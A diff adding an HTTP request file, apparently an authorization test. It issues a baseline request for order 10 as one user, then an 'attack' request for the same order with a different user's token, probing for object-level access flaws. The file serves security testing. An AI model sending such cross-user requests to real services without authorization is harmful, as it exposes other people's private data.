@@ -1,0 +1,7 @@
+### baseline as user_b (s-7:0, event f2fba102a5c84352be1525550dfe68bd)
+GET {{base_url}}/workshop/api/shop/orders/10
+authorization: Bearer {{user_b_token}}
+
+### attack as owner_a (s-7:1, event 80f9081d04e14e1fb1fdb863439a17d6)
+GET {{base_url}}/workshop/api/shop/orders/10
+authorization: Bearer {{owner_a_token}}
